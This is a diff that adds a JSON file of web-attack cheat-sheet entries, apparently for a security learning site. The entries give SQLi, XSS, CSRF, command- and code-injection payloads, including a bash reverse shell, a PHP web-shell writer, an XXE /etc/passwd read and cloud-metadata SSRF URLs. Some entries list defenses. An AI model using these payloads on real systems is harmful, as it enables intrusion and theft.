@@ -1,0 +1,90 @@
+[
+  {
+    "id": "sqli",
+    "cat": "web",
+    "name": "SQL Injection (SQLi)",
+    "diff": "medium",
+    "summary": "Injecting SQL queries to manipulate databases.",
+    "content": "<h2>SQL Injection</h2><p>Inserting malicious SQL statements into application queries to extract, modify, or delete database contents.</p><h2>Detection</h2><div class=\"cmd\">' OR '1'='1<br>\" OR \"1\"=\"1<br>' UNION SELECT NULL--<br>' AND SLEEP(5)--</div><h2>SQLmap</h2><div class=\"cmd\">sqlmap -u \"https://target.com/page?id=1\" --batch<br>sqlmap -u \"https://target.com/page?id=1\" --dbs<br>sqlmap -u \"https://target.com/page?id=1\" -D db -T users --dump</div><h2>Defense</h2><ul><li>Parameterized queries (prepared statements)</li><li>Input validation</li><li>WAF</li></ul>",
+    "slug": "sql-injection-sqli",
+    "category": "web",
+    "severity": "Medium"
+  },
+  {
+    "id": "xss",
+    "cat": "web",
+    "name": "Cross-Site Scripting (XSS)",
+    "diff": "medium",
+    "summary": "Injecting client-side scripts into web pages.",
+    "content": "<h2>XSS</h2><p>Injecting malicious scripts into benign web pages. Executes in victim browser.</p><h2>Types</h2><ul><li>Reflected - payload in URL</li><li>Stored - payload on server</li><li>DOM-based - client-side DOM manipulation</li></ul><h2>Payloads</h2><div class=\"cmd\">&lt;script&gt;alert('XSS')&lt;/script&gt;<br>&lt;img src=x onerror=alert(1)&gt;<br>&lt;svg onload=alert(1)&gt;</div><h2>Defense</h2><ul><li>Output encoding</li><li>Content Security Policy</li><li>HttpOnly cookies</li></ul>",
+    "slug": "cross-site-scripting-xss",
+    "category": "web",
+    "severity": "Medium"
+  },
+  {
+    "id": "csrf",
+    "cat": "web",
+    "name": "Cross-Site Request Forgery",
+    "diff": "medium",
+    "summary": "Forcing authenticated users to perform unintended actions.",
+    "content": "<h2>CSRF</h2><p>Forces authenticated users to execute unwanted actions using their active session.</p><h2>HTML PoC</h2><div class=\"cmd\">&lt;form action=\"https://target.com/api/transfer\" method=\"POST\"&gt;<br>&lt;input type=\"hidden\" name=\"to\" value=\"attacker\"&gt;<br>&lt;input type=\"hidden\" name=\"amount\" value=\"10000\"&gt;<br>&lt;/form&gt;<br>&lt;script&gt;document.forms[0].submit();&lt;/script&gt;</div><h2>Defense</h2><ul><li>CSRF tokens</li><li>SameSite cookies</li><li>Custom headers</li></ul>",
+    "slug": "cross-site-request-forgery",
+    "category": "web",
+    "severity": "Medium"
+  },
+  {
+    "id": "cmdinj",
+    "cat": "web",
+    "name": "Command Injection",
+    "diff": "critical",
+    "summary": "Executing arbitrary system commands through vulnerable applications.",
+    "content": "<h2>Command Injection</h2><p>Injecting OS commands through vulnerable application inputs. Leads to full server compromise.</p><h2>Payloads</h2><div class=\"cmd\">; ls<br>| whoami<br>|| id<br>&& cat /etc/passwd<br>`id`<br>$(id)</div><h2>Reverse Shell</h2><div class=\"cmd\"># Linux<br>; bash -c 'exec bash -i &>/dev/tcp/10.0.0.5/4444 <&1'<br># PowerShell<br>| powershell -NoP -NonI -W Hidden -Exec Bypass -c \"$c=...\"</div>",
+    "slug": "command-injection",
+    "category": "web",
+    "severity": "Medium"
+  },
+  {
+    "id": "codeinj",
+    "cat": "web",
+    "name": "Code Injection",
+    "diff": "critical",
+    "summary": "Injecting and executing arbitrary code on the server.",
+    "content": "<h2>Code Injection</h2><p>Injecting code evaluated by the server-side interpreter (PHP, Python, etc).</p><h2>PHP</h2><div class=\"cmd\">?code=phpinfo();<br>?code=system(\"id\");<br>?code=file_put_contents(\"shell.php\",\"<?php system($_GET[\\\"c\\\"]);?>\");</div><h2>Python eval</h2><div class=\"cmd\">__import__(\"os\").system(\"id\")</div>",
+    "slug": "code-injection",
+    "category": "web",
+    "severity": "Medium"
+  },
+  {
+    "id": "ldapi",
+    "cat": "web",
+    "name": "LDAP Injection",
+    "diff": "medium",
+    "summary": "Manipulating LDAP queries through application input.",
+    "content": "<h2>LDAP Injection</h2><p>Exploiting unsanitized input in LDAP queries to bypass auth or extract directory info.</p><h2>Payloads</h2><div class=\"cmd\">user=*&pass=*<br>user=admin)(|(uid=*&pass=*</div>",
+    "slug": "ldap-injection",
+    "category": "web",
+    "severity": "Medium"
+  },
+  {
+    "id": "xmli",
+    "cat": "web",
+    "name": "XML Injection (XXE)",
+    "diff": "medium",
+    "summary": "Manipulating XML parsers for XXE, SSRF.",
+    "content": "<h2>XXE</h2><p>XML External Entity attack to read files or perform SSRF.</p><div class=\"cmd\"><?xml version=\"1.0\"?><br><!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><br><root>&xxe;</root></div>",
+    "slug": "xml-injection-xxe",
+    "category": "web",
+    "severity": "Medium"
+  },
+  {
+    "id": "ssrf",
+    "cat": "web",
+    "name": "SSRF",
+    "diff": "critical",
+    "summary": "Server-side request forgery to internal services.",
+    "content": "<h2>SSRF</h2><p>Forcing a web server to make requests to attacker-specified destinations.</p><h2>Cloud Metadata</h2><div class=\"cmd\">http://169.254.169.254/latest/meta-data/<br>http://169.254.169.254/metadata/instance?api-version=2021-02-01</div><h2>Internal Targets</h2><div class=\"cmd\">http://localhost:9200/ (Elasticsearch)<br>http://127.0.0.1:6379/ (Redis)</div>",
+    "slug": "ssrf",
+    "category": "web",
+    "severity": "Medium"
+  }
+]
